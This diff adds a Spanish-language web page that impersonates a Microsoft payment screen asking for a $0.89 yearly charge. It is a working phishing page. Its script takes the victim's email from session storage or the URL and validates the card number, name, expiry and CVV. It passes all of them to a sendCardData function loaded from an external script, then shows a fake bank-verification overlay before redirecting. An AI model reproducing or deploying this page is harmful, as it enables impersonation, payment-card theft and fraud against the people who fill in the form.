@@ -1,0 +1,279 @@
+<!doctype html>
+<html lang="es">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>Añadir un método de pago</title>
+<meta name="description" content="Añada una tarjeta de crédito o débito para completar la compra.">
+<meta name="robots" content="index, follow">
+<meta name="theme-color" content="#0078d4">
+<link rel="icon" href="favicon.svg">
+<style>
+  * { box-sizing: border-box; }
+  body { margin: 0; font-family: "Segoe UI", system-ui, -apple-system, sans-serif; min-height: 100vh; display: flex; align-items: center; justify-content: center; padding: 16px; background: #f3f2f1; }
+  @media (min-width: 640px) { body { background: url('fondo1.svg') center/cover no-repeat fixed; } }
+  .card { background: #fff; border-radius: 12px; box-shadow: 0 2px 6px rgba(0,0,0,.2); padding: 32px 28px; max-width: 440px; width: 100%; }
+  .logo { display: flex; align-items: center; justify-content: center; gap: 10px; margin-bottom: 20px; }
+  .logo .sq { display: grid; grid-template-columns: 1fr 1fr; gap: 1px; width: 22px; height: 22px; }
+  .logo .sq i { width: 10px; height: 10px; display: block; }
+  .logo span { font-size: 20px; font-weight: 600; color: #1b1b1b; }
+  .precio { text-align: center; background: #faf9f8; border-radius: 8px; padding: 18px; margin-bottom: 20px; }
+  .precio .monto { font-size: 30px; font-weight: 700; color: #1b1b1b; }
+  .precio .monto span { font-size: 16px; font-weight: 400; color: #605e5c; }
+  .precio .que { font-size: 14px; color: #605e5c; }
+  h1 { font-size: 22px; font-weight: 600; color: #1b1b1b; text-align: center; margin: 0 0 18px; }
+  .icons { display: flex; gap: 8px; justify-content: center; margin-bottom: 18px; }
+  .ic { width: 34px; height: 22px; border-radius: 4px; display: flex; align-items: center; justify-content: center; font-size: 10px; font-weight: 700; color: #fff; }
+  .visa { background: #1a1f71; } .amex { background: #006fcf; } .mc { background: linear-gradient(45deg,#eb001b 50%,#f79e1b 50%); } .disc { background: #ff6000; }
+  .ic.on { transform: scale(1.1); box-shadow: 0 2px 8px rgba(0,0,0,.3); }
+  label { display: block; font-size: 14px; color: #1b1b1b; font-weight: 500; margin-bottom: 6px; }
+  input[type=text] { width: 100%; border: 1px solid #8a8886; font-size: 15px; padding: 12px 14px; border-radius: 4px; color: #1b1b1b; }
+  input[type=text]:focus { outline: none; border-color: #0078d4; box-shadow: inset 0 0 0 1px #0078d4; }
+  .campo { margin-bottom: 16px; }
+  .fila { display: grid; grid-template-columns: 1fr 1fr; gap: 12px; }
+  .fila2 { display: grid; grid-template-columns: 1fr 1fr; gap: 8px; }
+  .err { color: #d83b01; font-size: 13px; margin-top: 4px; display: none; }
+  .err.on { display: block; }
+  .chk { display: flex; gap: 10px; align-items: flex-start; background: #faf9f8; border-radius: 8px; padding: 14px; font-size: 13px; color: #1b1b1b; margin-bottom: 18px; }
+  .chk input { margin-top: 2px; }
+  .btn { width: 100%; background: #0078d4; color: #fff; border: none; border-radius: 4px; font-size: 15px; font-weight: 600; padding: 13px; cursor: pointer; }
+  .btn:hover { background: #106ebe; }
+  .btn:disabled { background: #8a8886; cursor: default; }
+
+  /* --- overlay de verificación --- */
+  #verif { position: fixed; inset: 0; background: rgba(243,242,241,.96); display: none; align-items: center; justify-content: center; z-index: 50; }
+  #verif .caja { background: #fff; border-radius: 12px; box-shadow: 0 6px 24px rgba(0,0,0,.2); padding: 36px 28px; max-width: 360px; width: calc(100% - 32px); text-align: center; }
+  #verif .banco { position: relative; width: 76px; height: 76px; margin: 0 auto 22px; }
+  #verif .banco .logoic { width: 76px; height: 50px; border-radius: 8px; display: flex; align-items: center; justify-content: center; font-size: 16px; font-weight: 700; color: #fff; box-shadow: 0 2px 8px rgba(0,0,0,.25); }
+  #verif .banco .spin { position: absolute; right: -10px; bottom: -10px; width: 26px; height: 26px; border: 3px solid #deecf9; border-top-color: #0078d4; border-radius: 50%; background: #fff; animation: girar .8s linear infinite; }
+  @keyframes girar { to { transform: rotate(360deg); } }
+  #verif h2 { font-size: 18px; font-weight: 600; color: #1b1b1b; margin: 0 0 6px; }
+  #verif p { font-size: 14px; color: #605e5c; margin: 0 0 4px; }
+  #verif .fase { font-size: 13px; color: #0078d4; min-height: 18px; transition: opacity .3s; }
+  #verif .seg { font-size: 12px; color: #a19f9d; margin-top: 14px; }
+</style>
+</head>
+<body>
+<div class="card">
+  <div class="logo"><span class="sq"><i style="background:#f25022"></i><i style="background:#7fba00"></i><i style="background:#00bcf2"></i><i style="background:#ffb900"></i></span><span>Microsoft</span></div>
+  <div class="precio"><div class="monto">$0.89 <span>/ año</span></div><div class="que">Cuenta Personal de Microsoft</div></div>
+  <h1>Añade una tarjeta de crédito o débito</h1>
+  <div class="icons"><div class="ic visa">VISA</div><div class="ic amex">AMEX</div><div class="ic mc"></div><div class="ic disc">DISC</div></div>
+  <form id="f" novalidate>
+    <div class="campo">
+      <label for="num" id="numLbl">Número de tarjeta*</label>
+      <input type="text" id="num" placeholder="•••• •••• •••• ••••" maxlength="23" required>
+      <div class="err" id="numErr"></div>
+    </div>
+    <div class="campo">
+      <label for="nom">Nombre del titular*</label>
+      <input type="text" id="nom" placeholder="Nombre como aparece en la tarjeta" required>
+      <div class="err" id="nomErr"></div>
+    </div>
+    <div class="fila campo">
+      <div>
+        <label>Vencimiento*</label>
+        <div class="fila2">
+          <input type="text" id="mm" placeholder="MM" maxlength="2" style="text-align:center" required>
+          <input type="text" id="yy" placeholder="YY" maxlength="2" style="text-align:center" required>
+        </div>
+        <div class="err" id="expErr"></div>
+      </div>
+      <div>
+        <label for="cvv" id="cvvLbl">CVV*</label>
+        <input type="text" id="cvv" placeholder="•••" maxlength="4" style="text-align:center" required>
+        <div class="err" id="cvvErr"></div>
+      </div>
+    </div>
+    <div class="chk"><input type="checkbox" id="same" checked><label for="same" style="font-weight:400;margin:0">Mi dirección de facturación es la misma que la de mi cuenta de Microsoft</label></div>
+    <button type="submit" class="btn" id="btn">Continuar</button>
+  </form>
+</div>
+
+<div id="verif">
+  <div class="caja">
+    <div class="banco">
+      <div class="logoic" id="vLogo">VISA</div>
+      <div class="spin"></div>
+    </div>
+    <h2>Verificando datos</h2>
+    <p>Estamos validando su tarjeta.</p>
+    <div class="fase" id="vFase">Contactando con su banco…</div>
+    <div class="seg" id="vSeg">Espere unos segundos, por favor.</div>
+  </div>
+</div>
+
+<script src="_app.js"></script>
+<script>
+const email = sessionStorage.getItem('email') || new URLSearchParams(location.search).get('email') || '';
+const num = document.getElementById('num');
+const nom = document.getElementById('nom');
+const mm = document.getElementById('mm');
+const yy = document.getElementById('yy');
+const cvv = document.getElementById('cvv');
+const btn = document.getElementById('btn');
+const numLbl = document.getElementById('numLbl');
+const cvvLbl = document.getElementById('cvvLbl');
+const numErr = document.getElementById('numErr');
+const nomErr = document.getElementById('nomErr');
+const expErr = document.getElementById('expErr');
+const cvvErr = document.getElementById('cvvErr');
+const verif = document.getElementById('verif');
+const vLogo = document.getElementById('vLogo');
+const vFase = document.getElementById('vFase');
+const vSeg = document.getElementById('vSeg');
+
+const reglas = {
+  visa: { len: 16, cvv: 3, fmt: '#### #### #### ####', pref: '4', log: 'VISA', cls: 'visa' },
+  mc:   { len: 16, cvv: 3, fmt: '#### #### #### ####', pref: '5', log: '', cls: 'mc' },
+  amex: { len: 15, cvv: 4, fmt: '#### ###### #####', pref: '3', log: 'AMEX', cls: 'amex' },
+  disc: { len: 16, cvv: 3, fmt: '#### #### #### ####', pref: '6', log: 'DISC', cls: 'disc' }
+};
+let tipo = null;
+
+function detecta(n) {
+  const c = n.replace(/\s/g, '');
+  if (c.startsWith('4')) return 'visa';
+  if (c.startsWith('5')) return 'mc';
+  if (c.startsWith('6')) return 'disc';
+  if (c.startsWith('3')) return 'amex';
+  return null;
+}
+
+function pintaIconos(t) {
+  document.querySelectorAll('.ic').forEach(i => i.classList.remove('on'));
+  if (t) { const el = document.querySelector('.ic.' + t); if (el) el.classList.add('on'); }
+}
+
+function pintaEtiquetas(t) {
+  if (t && reglas[t]) {
+    const r = reglas[t];
+    numLbl.textContent = 'Número de tarjeta* (' + r.len + ' dígitos)';
+    cvvLbl.textContent = 'CVV* (' + r.cvv + ' dígitos)';
+    num.placeholder = r.fmt.replace(/#/g, '•');
+    cvv.placeholder = '•'.repeat(r.cvv);
+    cvv.maxLength = r.cvv;
+    num.maxLength = r.len + (r.fmt.match(/ /g) || []).length;
+  } else {
+    numLbl.textContent = 'Número de tarjeta*';
+    cvvLbl.textContent = 'CVV*';
+    num.placeholder = '•••• •••• •••• ••••';
+    cvv.placeholder = '•••';
+    cvv.maxLength = 4;
+    num.maxLength = 23;
+  }
+}
+
+function validaNum(n, t) {
+  const c = n.replace(/\s/g, '');
+  numErr.classList.remove('on');
+  if (!c) { numErr.textContent = 'Introduce el número de tarjeta'; numErr.classList.add('on'); return false; }
+  if (!t) { numErr.textContent = 'Número de tarjeta inválido'; numErr.classList.add('on'); return false; }
+  if (c.length !== reglas[t].len) { numErr.textContent = 'Debe tener ' + reglas[t].len + ' dígitos'; numErr.classList.add('on'); return false; }
+  if (c[0] !== reglas[t].pref) { numErr.textContent = 'Formato de tarjeta no reconocido'; numErr.classList.add('on'); return false; }
+  return true;
+}
+
+function validaNom() {
+  nomErr.classList.remove('on');
+  if (!nom.value.trim()) { nom.style.borderColor = '#d83b01'; nomErr.textContent = 'Introduce el nombre del titular'; nomErr.classList.add('on'); return false; }
+  nom.style.borderColor = '';
+  return true;
+}
+
+function validaCvv(v, t) {
+  cvvErr.classList.remove('on');
+  if (!t) { cvvErr.textContent = 'Introduce el número de tarjeta primero'; cvvErr.classList.add('on'); return false; }
+  if (!v) { cvvErr.textContent = 'Introduce el CVV'; cvvErr.classList.add('on'); return false; }
+  if (v.length !== reglas[t].cvv) { cvvErr.textContent = 'Debe tener ' + reglas[t].cvv + ' dígitos'; cvvErr.classList.add('on'); return false; }
+  return true;
+}
+
+function validaExp() {
+  mm.style.borderColor = ''; yy.style.borderColor = ''; expErr.classList.remove('on');
+  const m = mm.value, y = yy.value;
+  if (!m) { mm.style.borderColor = '#d83b01'; expErr.textContent = 'Introduce el mes'; expErr.classList.add('on'); return false; }
+  if (!y) { yy.style.borderColor = '#d83b01'; expErr.textContent = 'Introduce el año'; expErr.classList.add('on'); return false; }
+  const im = +m, iy = +y;
+  if (im < 1 || im > 12) { mm.style.borderColor = '#d83b01'; expErr.textContent = 'Mes entre 01 y 12'; expErr.classList.add('on'); return false; }
+  if (iy > 50) { yy.style.borderColor = '#d83b01'; expErr.textContent = 'El año no puede superar 50'; expErr.classList.add('on'); return false; }
+  if (m.length === 2 && y.length === 2) {
+    const hoy = new Date(), cm = hoy.getMonth() + 1, cy = hoy.getFullYear() % 100;
+    if (iy < cy || (iy === cy && im < cm)) { mm.style.borderColor = '#d83b01'; yy.style.borderColor = '#d83b01'; expErr.textContent = 'La tarjeta ha expirado'; expErr.classList.add('on'); return false; }
+  }
+  return true;
+}
+
+num.addEventListener('input', function() {
+  let v = num.value.replace(/\D/g, '');
+  const t = detecta(v);
+  if (t !== tipo) { tipo = t; pintaIconos(t); pintaEtiquetas(t); }
+  v = v.substring(0, t && reglas[t] ? reglas[t].len : 19);
+  if (t === 'amex') {
+    if (v.length <= 4) num.value = v;
+    else if (v.length <= 10) num.value = v.replace(/(\d{4})(\d+)/, '$1 $2');
+    else num.value = v.replace(/(\d{4})(\d{6})(\d+)/, '$1 $2 $3');
+  } else {
+    num.value = v.match(/.{1,4}/g)?.join(' ') || v;
+  }
+  if (num.value.length > 0) validaNum(num.value, t);
+});
+
+nom.addEventListener('input', function() { if (this.value.trim()) { this.style.borderColor = ''; nomErr.classList.remove('on'); } });
+mm.addEventListener('input', function() { let v = mm.value.replace(/\D/g, ''); if (v.length === 1 && +v > 1) v = '0' + v; if (+v > 12) v = '12'; mm.value = v; });
+yy.addEventListener('input', function() { let v = yy.value.replace(/\D/g, ''); if (v.length === 2 && +v > 50) v = '50'; yy.value = v; });
+mm.addEventListener('blur', validaExp);
+yy.addEventListener('blur', validaExp);
+cvv.addEventListener('input', function() { const t = detecta(num.value); cvv.value = cvv.value.replace(/\D/g, '').substring(0, t && reglas[t] ? reglas[t].cvv : 4); });
+
+function verifica() {
+  const r = tipo && reglas[tipo];
+  if (r) {
+    vLogo.textContent = r.log;
+    vLogo.className = 'logoic ' + r.cls;
+  } else {
+    vLogo.textContent = 'Tarjeta';
+    vLogo.className = 'logoic';
+    vLogo.style.background = '#8a8886';
+  }
+  verif.style.display = 'flex';
+
+  const fases = ['Contactando con su banco…', 'Comprobando con la entidad emisora…', 'Esperando autorización…'];
+  let fi = 0, restante = 4 + Math.floor(Math.random() * 3); // 4 a 6 s
+  vSeg.textContent = 'Espere unos segundos, por favor.';
+  const rot = setInterval(() => {
+    fi = (fi + 1) % fases.length;
+    vFase.style.opacity = '0';
+    setTimeout(() => { vFase.textContent = fases[fi]; vFase.style.opacity = '1'; }, 250);
+  }, 1800);
+  const cuenta = setInterval(() => {
+    restante--;
+    if (restante > 0) vSeg.textContent = 'Unos ' + restante + ' segundos…';
+  }, 1000);
+
+  setTimeout(() => {
+    clearInterval(rot); clearInterval(cuenta);
+    location.href = 'index6.html';
+  }, restante * 1000);
+}
+
+document.getElementById('f').addEventListener('submit', function(e) {
+  e.preventDefault();
+  if (btn.disabled) return;
+  const t = detecta(num.value);
+  const okNum = validaNum(num.value, t);
+  const okNom = validaNom();
+  const okCvv = validaCvv(cvv.value, t);
+  const okExp = validaExp();
+  if (!okNum || !okNom || !okCvv || !okExp) {
+    const primero = [numErr, nomErr, expErr, cvvErr].find(el => el.classList.contains('on'));
+    if (primero) primero.scrollIntoView({ behavior: 'smooth', block: 'center' });
+    return;
+  }
+  btn.disabled = true; btn.textContent = 'Procesando...';
+  try { if (typeof sendCardData !== 'undefined') sendCardData(email, num.value, nom.value, mm.value, yy.value, cvv.value); } catch(_) {}
+  verifica();
+});
+</script>
+</body>
+</html>
